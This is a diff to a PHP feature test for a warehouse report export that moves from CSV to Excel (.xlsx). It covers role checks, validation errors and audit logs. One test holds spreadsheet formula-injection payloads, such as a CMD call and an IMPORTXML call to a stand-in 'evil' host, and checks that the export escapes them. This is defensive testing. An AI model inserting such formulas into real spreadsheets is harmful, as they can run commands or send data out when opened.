@@ -7,6 +7,7 @@ namespace Tests\Feature\D2;
 use App\Contracts\D2\StockBalanceQueryServiceInterface;
 use App\Contracts\D2\StockLedgerQueryServiceInterface;
 use App\Contracts\D2\WarehouseQueryServiceInterface;
+use App\Libraries\ExcelExportService;
 use App\Modules\D2\Exceptions\DomainValidationException;
 use App\Modules\D2\Services\SpbbPostingService;
 use App\Modules\D2\Services\StockMutationService;
@@ -16,14 +17,15 @@ use CodeIgniter\Database\BaseConnection;
 use CodeIgniter\Test\CIUnitTestCase;
 use CodeIgniter\Test\FeatureTestTrait;
 use Config\Services;
+use PhpOffice\PhpSpreadsheet\IOFactory;
 use Tests\Support\D2\InMemoryAuditLogService;
 use Tests\Support\D2\TestDbResult;
 
 /**
- * Automated tests for Warehouse CSV & PDF Export (UC-29, Tabel 2.4, FR-SYS-07*, FR-D2-14*, NFR-SEC-09*):
- * - TC-D2-14-1 (Export Kartu Stok, Saldo, Monitoring Umur, Master Gudang dalam CSV & PDF + audit log + HTTP routes)
+ * Automated tests for Warehouse Excel (.xlsx) & PDF Export (UC-29, Tabel 2.4, FR-SYS-07*, FR-D2-14*, NFR-SEC-09*):
+ * - TC-D2-14-1 (Export Kartu Stok, Saldo, Monitoring Umur, Master Gudang dalam XLSX & PDF + audit log + HTTP routes)
  * - TC-D2-14-2 (Export Dokumen SPBB PDF: SINGLE_SPBB 2 TTD & RECAP_BY_PRO 3 TTD + HTTP routes)
- * - TC-SYS-07-2 (Sanitasi CSV Injection =, +, -, @, \t, \r + UTF-8 BOM)
+ * - TC-SYS-07-2 (Sanitasi Excel Formula Injection =, +, -, @, \t, \r)
  * - TC-SYS-07-3 (Tolak RBAC/format Tabel 2.4 VAL-123/124 + ACCESS_DENIED log, VAL-125..127)
  */
 final class WarehouseExportTest extends CIUnitTestCase
@@ -38,7 +40,7 @@ final class WarehouseExportTest extends CIUnitTestCase
         parent::tearDown();
     }
 
-    public function testTcD2141ExportsAllWarehouseReportsInCsvAndPdfWithAuditAndHttpRoutes(): void
+    public function testTcD2141ExportsAllWarehouseReportsInXlsxAndPdfWithAuditAndHttpRoutes(): void
     {
         $h       = $this->createHarness();
         $service = $h['service'];
@@ -52,11 +54,12 @@ final class WarehouseExportTest extends CIUnitTestCase
             'ip_address'     => '127.0.0.1',
         ];
 
-        // 1. Kartu Stok CSV + PDF
-        $scCsv = $service->export('stock_card', 'csv', ['warehouse_code' => 'WH-RM', 'start_date' => '2026-12-01', 'end_date' => '2026-12-15'], $actor);
-        $this->assertSame('kartu_stok_20261215_143045.csv', $scCsv['filename']);
-        $this->assertStringStartsWith("\xEF\xBB\xBF", $scCsv['content']);
-        $this->assertStringContainsString('RCV-202612-0001', $scCsv['content']);
+        // 1. Kartu Stok XLSX + PDF
+        $scXlsx = $service->export('stock_card', 'xlsx', ['warehouse_code' => 'WH-RM', 'start_date' => '2026-12-01', 'end_date' => '2026-12-15'], $actor);
+        $this->assertSame('kartu_stok_20261215_143045.xlsx', $scXlsx['filename']);
+        $this->assertSame(ExcelExportService::MIME_XLSX, $scXlsx['mime_type']);
+        $this->assertStringStartsWith("PK\x03\x04", $scXlsx['content']);
+        $this->assertStringContainsString('RCV-202612-0001', $this->xlsxToText($scXlsx['content']));
 
         $scPdf = $service->export('stock_card', 'pdf', ['warehouse_code' => 'WH-RM'], $actor);
         $this->assertSame('kartu_stok_20261215_143045.pdf', $scPdf['filename']);
@@ -67,27 +70,30 @@ final class WarehouseExportTest extends CIUnitTestCase
         $this->assertStringContainsString('Agus Gudang', (string) $scPdf['html_preview']);
         $this->assertStringContainsString('15/12/2026 14:30 WIB', (string) $scPdf['html_preview']);
 
-        // 2. Rekap Saldo CSV + PDF
-        $balCsv = $service->export('stock_balances', 'csv', ['warehouse_code' => 'WH-FG'], $actor);
-        $this->assertSame('saldo_stok_20261215_143045.csv', $balCsv['filename']);
+        // 2. Rekap Saldo XLSX + PDF
+        $balXlsx = $service->export('stock_balances', 'xlsx', ['warehouse_code' => 'WH-FG'], $actor);
+        $this->assertSame('saldo_stok_20261215_143045.xlsx', $balXlsx['filename']);
+        $this->assertStringStartsWith("PK\x03\x04", $balXlsx['content']);
         $balPdf = $service->export('stock_balances', 'pdf', ['warehouse_code' => 'WH-FG'], $actor);
         $this->assertStringStartsWith('%PDF-', $balPdf['content']);
 
-        // 3. Near-Expiry / Expired Dashboard Monitoring CSV + PDF
-        $expCsv = $service->export('expiry_monitor', 'csv', ['age_filter' => 'NEAR_EXPIRY'], $actor);
-        $this->assertSame('monitoring_umur_stok_20261215_143045.csv', $expCsv['filename']);
-        $this->assertSame(1, $expCsv['row_count']);
+        // 3. Near-Expiry / Expired Dashboard Monitoring XLSX + PDF
+        $expXlsx = $service->export('expiry_monitor', 'xlsx', ['age_filter' => 'NEAR_EXPIRY'], $actor);
+        $this->assertSame('monitoring_umur_stok_20261215_143045.xlsx', $expXlsx['filename']);
+        $this->assertSame(1, $expXlsx['row_count']);
+        $this->assertStringStartsWith("PK\x03\x04", $expXlsx['content']);
         $expPdf = $service->export('expiry_monitor', 'pdf', ['age_filter' => 'NEAR_EXPIRY'], $actor);
         $this->assertStringStartsWith('%PDF-', $expPdf['content']);
 
-        // 4. Master Warehouse & Location CSV + PDF (ppic_manager also allowed)
+        // 4. Master Warehouse & Location XLSX + PDF (ppic_manager also allowed)
         $ppicActor = ['user_id' => 4, 'username' => 'ppic_jfn', 'full_name' => 'Fajar PPIC', 'role_code' => 'ppic_manager'];
-        $whCsv     = $service->export('warehouses', 'csv', [], $ppicActor);
-        $this->assertSame('master_warehouse_location_20261215_143045.csv', $whCsv['filename']);
+        $whXlsx    = $service->export('warehouses', 'xlsx', [], $ppicActor);
+        $this->assertSame('master_warehouse_location_20261215_143045.xlsx', $whXlsx['filename']);
+        $this->assertStringStartsWith("PK\x03\x04", $whXlsx['content']);
         $whPdf = $service->export('warehouses', 'pdf', [], $ppicActor);
         $this->assertStringStartsWith('%PDF-', $whPdf['content']);
 
-        // 5. Production staff allowed read-only CSV & PDF for Kartu Stok
+        // 5. Production staff allowed read-only XLSX & PDF for Kartu Stok
         $prodActor = ['user_id' => 5, 'username' => 'prod_jfn', 'full_name' => 'Budi Produksi', 'role_code' => 'production'];
         $prodPdf   = $service->export('stock_card', 'pdf', [], $prodActor);
         $this->assertStringStartsWith('%PDF-', $prodPdf['content']);
@@ -100,21 +106,23 @@ final class WarehouseExportTest extends CIUnitTestCase
             $this->assertSame('SUCCESS', $log['status']);
             $this->assertSame('D2', $log['domain_code']);
             $this->assertArrayHasKey('format', $log['payload']);
+            $this->assertContains($log['payload']['format'], ['XLSX', 'PDF']);
             $this->assertArrayHasKey('filters', $log['payload']);
         }
 
         // 6. HTTP Feature route verification via CodeIgniter FeatureTestTrait
         Services::injectMock('warehouseExport', $service);
 
-        $resCsv = $this->withSession([
+        $resXlsx = $this->withSession([
             'user_id'   => 6,
             'username'  => 'wh_jfn',
             'full_name' => 'Agus Gudang',
             'role_code' => 'warehouse',
-        ])->get('warehouse/stock-card/export/csv?warehouse_code=WH-RM');
-        $resCsv->assertStatus(200);
-        $this->assertStringContainsString('attachment; filename="kartu_stok_20261215_143045.csv"', $resCsv->response()->getHeaderLine('Content-Disposition'));
-        $this->assertStringStartsWith("\xEF\xBB\xBF", (string) $resCsv->response()->getBody());
+        ])->get('warehouse/stock-card/export/xlsx?warehouse_code=WH-RM');
+        $resXlsx->assertStatus(200);
+        $this->assertStringContainsString(ExcelExportService::MIME_XLSX, $resXlsx->response()->getHeaderLine('Content-Type'));
+        $this->assertStringContainsString('attachment; filename="kartu_stok_20261215_143045.xlsx"', $resXlsx->response()->getHeaderLine('Content-Disposition'));
+        $this->assertStringStartsWith("PK\x03\x04", (string) $resXlsx->response()->getBody());
 
         $resDashPdf = $this->withSession([
             'user_id'   => 6,
@@ -125,14 +133,15 @@ final class WarehouseExportTest extends CIUnitTestCase
         $resDashPdf->assertStatus(200);
         $this->assertStringStartsWith('%PDF-', (string) $resDashPdf->response()->getBody());
 
-        $resWhCsv = $this->withSession([
+        $resWhXlsx = $this->withSession([
             'user_id'   => 4,
             'username'  => 'ppic_jfn',
             'full_name' => 'Fajar PPIC',
             'role_code' => 'ppic_manager',
-        ])->get('master/warehouses/export/csv');
-        $resWhCsv->assertStatus(200);
-        $this->assertStringContainsString('master_warehouse_location_20261215_143045.csv', $resWhCsv->response()->getHeaderLine('Content-Disposition'));
+        ])->get('master/warehouses/export/xlsx');
+        $resWhXlsx->assertStatus(200);
+        $this->assertStringContainsString('master_warehouse_location_20261215_143045.xlsx', $resWhXlsx->response()->getHeaderLine('Content-Disposition'));
+        $this->assertStringStartsWith("PK\x03\x04", (string) $resWhXlsx->response()->getBody());
     }
 
     public function testTcD2142ExportsSpbbPdfInSingleAndRecapByProModes(): void
@@ -243,7 +252,7 @@ final class WarehouseExportTest extends CIUnitTestCase
         $this->assertStringNotContainsString('mode=per_spbb', $fromDetailBody);
     }
 
-    public function testTcSys072SanitizesCsvFormulaInjectionCharactersWithUtf8Bom(): void
+    public function testTcSys072SanitizesExcelFormulaInjectionCharacters(): void
     {
         $h = $this->createHarness([
             'injectionNotes' => [
@@ -257,15 +266,16 @@ final class WarehouseExportTest extends CIUnitTestCase
         ]);
 
         $actor = ['user_id' => 6, 'username' => 'wh_jfn', 'full_name' => 'Agus Gudang', 'role_code' => 'warehouse'];
-        $res   = $h['service']->export('stock_card', 'csv', [], $actor);
+        $res   = $h['service']->export('stock_card', 'xlsx', [], $actor);
 
-        $this->assertStringStartsWith("\xEF\xBB\xBF", $res['content']);
-        $this->assertStringContainsString("'=CMD(\"\"calc\"\")", $res['content']);
-        $this->assertStringContainsString("'+SUM(A1:A2)", $res['content']);
-        $this->assertStringContainsString("'-10+20", $res['content']);
-        $this->assertStringContainsString("'@IMPORTXML(\"\"http://evil\"\")", $res['content']);
-        $this->assertStringContainsString("'\tHYPERLINK", $res['content']);
-        $this->assertStringContainsString("'\r=1+1", $res['content']);
+        $this->assertStringStartsWith("PK\x03\x04", $res['content']);
+        $text = $this->xlsxToText($res['content']);
+        $this->assertStringContainsString("'=CMD(\"calc\")", $text);
+        $this->assertStringContainsString("'+SUM(A1:A2)", $text);
+        $this->assertStringContainsString("'-10+20", $text);
+        $this->assertStringContainsString("'@IMPORTXML(\"http://evil\")", $text);
+        $this->assertStringContainsString("'\tHYPERLINK", $text);
+        $this->assertStringContainsString("'\n=1+1", $text);
     }
 
     public function testTcSys073EnforcesRbacFormatValidationBoundsAndLogsDenials(): void
@@ -280,10 +290,10 @@ final class WarehouseExportTest extends CIUnitTestCase
         $admActor  = ['user_id' => 1, 'username' => 'admin_jfn', 'full_name' => 'Andi Admin', 'role_code' => 'admin_master'];
         $slsActor  = ['user_id' => 2, 'username' => 'sales_jfn', 'full_name' => 'Dina Sales', 'role_code' => 'sales'];
 
-        // 1. Warehouse exports SPBB as CSV -> 403 VAL-124
+        // 1. Warehouse exports SPBB as XLSX -> 403 VAL-124
         try {
-            $service->export('spbb', 'csv', ['scope' => 'SINGLE_SPBB', 'spbb_id' => 1], $whActor);
-            $this->fail('Expected 403 VAL-124 for warehouse SPBB CSV');
+            $service->export('spbb', 'xlsx', ['scope' => 'SINGLE_SPBB', 'spbb_id' => 1], $whActor);
+            $this->fail('Expected 403 VAL-124 for warehouse SPBB XLSX');
         } catch (DomainValidationException $e) {
             $this->assertSame(403, $e->getHttpStatus());
             $this->assertSame('VAL-124', $e->getErrorCode());
@@ -301,7 +311,7 @@ final class WarehouseExportTest extends CIUnitTestCase
         // 3. Production exports non-stock-card (stock_balances, expiry_monitor, warehouses) -> 403 VAL-123
         foreach (['stock_balances', 'expiry_monitor', 'warehouses'] as $forbiddenType) {
             try {
-                $service->export($forbiddenType, 'csv', [], $prodActor);
+                $service->export($forbiddenType, 'xlsx', [], $prodActor);
                 $this->fail("Expected 403 VAL-123 for production {$forbiddenType}");
             } catch (DomainValidationException $e) {
                 $this->assertSame(403, $e->getHttpStatus());
@@ -309,7 +319,7 @@ final class WarehouseExportTest extends CIUnitTestCase
             }
         }
 
-        // 4. Admin Master exports Master Warehouse as PDF (CSV only in Tabel 2.4) -> 403 VAL-124
+        // 4. Admin Master exports Master Warehouse as PDF (XLSX only in Tabel 2.4) -> 403 VAL-124
         try {
             $service->export('warehouses', 'pdf', [], $admActor);
             $this->fail('Expected 403 VAL-124 for admin_master warehouse PDF');
@@ -320,7 +330,7 @@ final class WarehouseExportTest extends CIUnitTestCase
 
         // 5. Sales exports Kartu Stok -> 403 VAL-123
         try {
-            $service->export('stock_card', 'csv', [], $slsActor);
+            $service->export('stock_card', 'xlsx', [], $slsActor);
             $this->fail('Expected 403 VAL-123 for sales stock_card');
         } catch (DomainValidationException $e) {
             $this->assertSame(403, $e->getHttpStatus());
@@ -336,7 +346,7 @@ final class WarehouseExportTest extends CIUnitTestCase
 
         // 6. VAL-125 reversed date range
         try {
-            $service->export('stock_card', 'csv', ['start_date' => '2026-12-20', 'end_date' => '2026-12-01'], $whActor);
+            $service->export('stock_card', 'xlsx', ['start_date' => '2026-12-20', 'end_date' => '2026-12-01'], $whActor);
             $this->fail('Expected 422 VAL-125 for reversed date range');
         } catch (DomainValidationException $e) {
             $this->assertSame(422, $e->getHttpStatus());
@@ -346,18 +356,18 @@ final class WarehouseExportTest extends CIUnitTestCase
         // 7. VAL-126 empty dataset
         $emptyHarness = $this->createHarness(['empty' => true]);
         try {
-            $emptyHarness['service']->export('stock_card', 'csv', [], $whActor);
+            $emptyHarness['service']->export('stock_card', 'xlsx', [], $whActor);
             $this->fail('Expected 422 VAL-126 for empty dataset');
         } catch (DomainValidationException $e) {
             $this->assertSame(422, $e->getHttpStatus());
             $this->assertSame('VAL-126', $e->getErrorCode());
         }
 
-        // 8. VAL-127 max rows exceeded (10,001 CSV & 1,001 PDF)
+        // 8. VAL-127 max rows exceeded (10,001 XLSX & 1,001 PDF)
         $bigHarness = $this->createHarness(['ledgerTotal' => 10001]);
         try {
-            $bigHarness['service']->export('stock_card', 'csv', [], $whActor);
-            $this->fail('Expected 422 VAL-127 for >10,000 CSV rows');
+            $bigHarness['service']->export('stock_card', 'xlsx', [], $whActor);
+            $this->fail('Expected 422 VAL-127 for >10,000 XLSX rows');
         } catch (DomainValidationException $e) {
             $this->assertSame(422, $e->getHttpStatus());
             $this->assertSame('VAL-127', $e->getErrorCode());
@@ -372,30 +382,56 @@ final class WarehouseExportTest extends CIUnitTestCase
             $this->assertSame('VAL-127', $e->getErrorCode());
         }
 
-        // 9. HTTP route returns 403 on SPBB CSV and unauthorized role, and 401 on unauthenticated API
+        // 9. HTTP route returns 403 on SPBB XLSX, legacy CSV, and unauthorized role, and 401 on unauthenticated API
         Services::injectMock('warehouseExport', $service);
 
-        $httpSpbbCsv = $this->withSession([
+        $httpSpbbXlsx = $this->withSession([
             'user_id'   => 6,
             'username'  => 'wh_jfn',
             'full_name' => 'Agus Gudang',
             'role_code' => 'warehouse',
-        ])->get('warehouse/spbb/1/export/csv');
-        $httpSpbbCsv->assertStatus(403);
+        ])->get('warehouse/spbb/1/export/xlsx');
+        $httpSpbbXlsx->assertStatus(403);
+
+        $httpLegacyCsv = $this->withSession([
+            'user_id'   => 6,
+            'username'  => 'wh_jfn',
+            'full_name' => 'Agus Gudang',
+            'role_code' => 'warehouse',
+        ])->get('warehouse/stock-card/export/csv');
+        $httpLegacyCsv->assertStatus(403);
 
         $httpSales = $this->withSession([
             'user_id'   => 2,
             'username'  => 'sales_jfn',
             'full_name' => 'Dina Sales',
             'role_code' => 'sales',
-        ])->get('warehouse/dashboard/export/csv');
+        ])->get('warehouse/dashboard/export/xlsx');
         $httpSales->assertStatus(403);
 
         $_SESSION      = [];
         $httpApiUnauth = $this->withSession([])
             ->withHeaders(['Accept' => 'application/json'])
-            ->get('api/v1/inventory/exports/stock_card/csv');
+            ->get('api/v1/inventory/exports/stock_card/xlsx');
         $httpApiUnauth->assertStatus(401);
+    }
+
+    private function xlsxToText(string $binary): string
+    {
+        $tmpFile = tempnam(sys_get_temp_dir(), 'd2-xlsx-test-');
+        $this->assertIsString($tmpFile);
+        try {
+            file_put_contents($tmpFile, $binary);
+            $sheet = IOFactory::load($tmpFile)->getActiveSheet();
+            $lines = [];
+            foreach ($sheet->toArray(null, true, false, false) as $row) {
+                $lines[] = implode(' | ', array_map(static fn ($v): string => (string) ($v ?? ''), $row));
+            }
+
+            return implode("\n", $lines);
+        } finally {
+            @unlink($tmpFile);
+        }
     }
 
     /**
